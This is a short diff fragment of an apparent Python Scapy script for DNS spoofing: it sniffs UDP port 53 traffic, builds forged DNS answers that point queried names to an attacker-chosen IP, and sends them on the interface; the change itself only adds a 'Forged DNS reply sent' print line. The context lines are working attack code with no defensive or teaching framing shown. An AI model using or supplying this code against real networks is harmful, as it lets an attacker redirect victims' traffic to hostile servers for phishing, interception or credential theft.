@@ -31,6 +31,7 @@ def handle(packet):
             an=DNSRR(rrname=qname, rdata=spoofIP, ttl=300) 
         )
     )
+    print("Forged DNS reply sent")
     sendp(forged, iface=interface, verbose=0)
 
 sniff(iface=interface, filter="udp port 53", prn=handle, store=0)
